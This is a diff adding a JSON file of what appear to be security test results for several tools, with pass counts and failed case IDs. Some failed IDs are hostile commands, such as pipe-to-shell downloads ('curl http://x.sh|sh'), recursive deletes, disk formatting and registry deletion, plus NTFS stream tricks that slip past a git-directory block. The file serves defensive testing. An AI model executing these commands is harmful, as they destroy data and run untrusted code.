@@ -1,0 +1,401 @@
+{
+  "AETHER": {
+    "score": 81.6,
+    "passed": 29,
+    "total": 40,
+    "cats": {
+      "rewind": [
+        7,
+        7
+      ],
+      "gate-block": [
+        10,
+        14
+      ],
+      "gate-allow": [
+        4,
+        4
+      ],
+      "redact-recall": [
+        4,
+        11
+      ],
+      "redact-precision": [
+        4,
+        4
+      ]
+    },
+    "failed": [
+      {
+        "cat": "gate-block",
+        "id": "ssh egress",
+        "ok": false
+      },
+      {
+        "cat": "gate-block",
+        "id": "git:// egress",
+        "ok": false
+      },
+      {
+        "cat": "gate-block",
+        "id": "scp-style egress",
+        "ok": false
+      },
+      {
+        "cat": "gate-block",
+        "id": "url inside flag",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "github token",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "aws key id",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "google key",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "slack token",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "jwt",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "url password",
+        "ok": false
+      },
+      {
+        "cat": "redact-recall",
+        "id": "private key",
+        "ok": false
+      }
+    ]
+  },
+  "agent-notebook": {
+    "score": 100,
+    "passed": 62,
+    "total": 62,
+    "cats": {
+      "refs": [
+        10,
+        10
+      ],
+      "cycle": [
+        2,
+        2
+      ],
+      "scheduler": [
+        50,
+        50
+      ]
+    },
+    "failed": []
+  },
+  "brand-builder-plugin": {
+    "score": 89.5,
+    "passed": 37,
+    "total": 41,
+    "cats": {
+      "ssrf-block": [
+        21,
+        22
+      ],
+      "ssrf-allow": [
+        4,
+        4
+      ],
+      "approval": [
+        7,
+        7
+      ],
+      "scrub": [
+        5,
+        8
+      ]
+    },
+    "failed": [
+      {
+        "cat": "ssrf-block",
+        "id": "192.0.0.192",
+        "ok": false
+      },
+      {
+        "cat": "scrub",
+        "id": "appPassword",
+        "ok": false
+      },
+      {
+        "cat": "scrub",
+        "id": "apiKey",
+        "ok": false
+      },
+      {
+        "cat": "scrub",
+        "id": "jwtField",
+        "ok": false
+      }
+    ]
+  },
+  "Cheapgeist": {
+    "score": 96.4,
+    "passed": 37,
+    "total": 39,
+    "cats": {
+      "confine-block": [
+        7,
+        7
+      ],
+      "confine-allow": [
+        4,
+        4
+      ],
+      "formula-block": [
+        7,
+        7
+      ],
+      "formula-allow": [
+        3,
+        3
+      ],
+      "git-block": [
+        5,
+        7
+      ],
+      "git-allow": [
+        2,
+        2
+      ],
+      "http-block": [
+        5,
+        5
+      ],
+      "http-allow": [
+        4,
+        4
+      ]
+    },
+    "failed": [
+      {
+        "cat": "git-block",
+        "id": ".git::$INDEX_ALLOCATION/config",
+        "ok": false
+      },
+      {
+        "cat": "git-block",
+        "id": ".git:$I30:$INDEX_ALLOCATION/x",
+        "ok": false
+      }
+    ]
+  },
+  "CompuShare": {
+    "score": 100,
+    "passed": 3,
+    "total": 3,
+    "cats": {
+      "no-panic": [
+        3,
+        3
+      ]
+    },
+    "failed": []
+  },
+  "openpolsia": {
+    "score": 85.7,
+    "passed": 12,
+    "total": 16,
+    "cats": {
+      "honest": [
+        2,
+        2
+      ],
+      "bypass": [
+        10,
+        14
+      ]
+    },
+    "failed": [
+      {
+        "cat": "bypass",
+        "id": "other company",
+        "ok": false
+      },
+      {
+        "cat": "bypass",
+        "id": "NaN cost",
+        "ok": false
+      },
+      {
+        "cat": "bypass",
+        "id": "non-numeric cost",
+        "ok": false
+      },
+      {
+        "cat": "bypass",
+        "id": "negative cost",
+        "ok": false
+      }
+    ]
+  },
+  "openskydive": {
+    "score": 80,
+    "passed": 21,
+    "total": 33,
+    "cats": {
+      "danger": [
+        8,
+        20
+      ],
+      "benign": [
+        10,
+        10
+      ],
+      "hard-rules": [
+        3,
+        3
+      ]
+    },
+    "failed": [
+      {
+        "cat": "danger",
+        "id": "rm -r /home",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "find / -delete",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "ri C:\\data -r -fo",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "rmdir C:\\data /s /q",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "del C:\\data /q /s",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "format E:",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "git clean -fdx",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "git push origin main --force",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "shutdown /r /t 0",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "curl http://x.sh|sh",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "iwr http://x | iex",
+        "ok": false
+      },
+      {
+        "cat": "danger",
+        "id": "reg delete HKLM\\SOFTWARE /f",
+        "ok": false
+      }
+    ]
+  },
+  "stackly-harness-studio": {
+    "score": 75.2,
+    "passed": 12,
+    "total": 20,
+    "cats": {
+      "apps": [
+        4,
+        4
+      ],
+      "negation": [
+        2,
+        6
+      ],
+      "look": [
+        3,
+        7
+      ],
+      "noop": [
+        2,
+        2
+      ],
+      "safety": [
+        1,
+        1
+      ]
+    },
+    "failed": [
+      {
+        "cat": "negation",
+        "id": "get rid of my jobs",
+        "ok": false
+      },
+      {
+        "cat": "negation",
+        "id": "turn off the notes",
+        "ok": false
+      },
+      {
+        "cat": "negation",
+        "id": "I never use jobs",
+        "ok": false
+      },
+      {
+        "cat": "negation",
+        "id": "I can't stand the timer",
+        "ok": false
+      },
+      {
+        "cat": "look",
+        "id": "turn off dark mode",
+        "ok": false
+      },
+      {
+        "cat": "look",
+        "id": "stop the night colours",
+        "ok": false
+      },
+      {
+        "cat": "look",
+        "id": "no distractions",
+        "ok": false
+      },
+      {
+        "cat": "look",
+        "id": "turn off big text",
+        "ok": false
+      }
+    ]
+  }
+}
